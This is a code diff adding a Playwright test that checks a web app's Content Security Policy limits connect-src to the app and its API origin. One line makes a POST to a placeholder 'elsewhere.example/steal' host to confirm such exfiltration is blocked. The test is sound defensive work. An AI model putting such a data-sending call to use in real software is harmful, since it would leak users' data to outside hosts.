@@ -148,3 +148,14 @@ test('production security headers (from vercel.json) are served and the app work
   await expect(page.locator('.viewer img')).toBeVisible();
   expect(errors.filter((e) => /Content Security Policy/i.test(e))).toEqual([]);
 });
+
+test('CSP connect-src allows only the app and the API origin; other origins are blocked', async ({ page }) => {
+  const res = await page.goto('/');
+  const csp = res!.headers()['content-security-policy'];
+  // Production lists the Render API; the preview server swaps in the mock API origin only.
+  expect(csp).toMatch(/connect-src 'self' https:\/\/api\.test;/);
+  expect(csp).not.toMatch(/connect-src[^;]*\bhttps:(\s|;)/); // no blanket https: wildcard
+  const outcome = await page.evaluate(() =>
+    fetch('https://elsewhere.example/steal', { method: 'POST', body: 'x' }).then(() => 'sent', (e) => String(e)));
+  expect(outcome).toMatch(/TypeError|Failed to fetch/);
+});
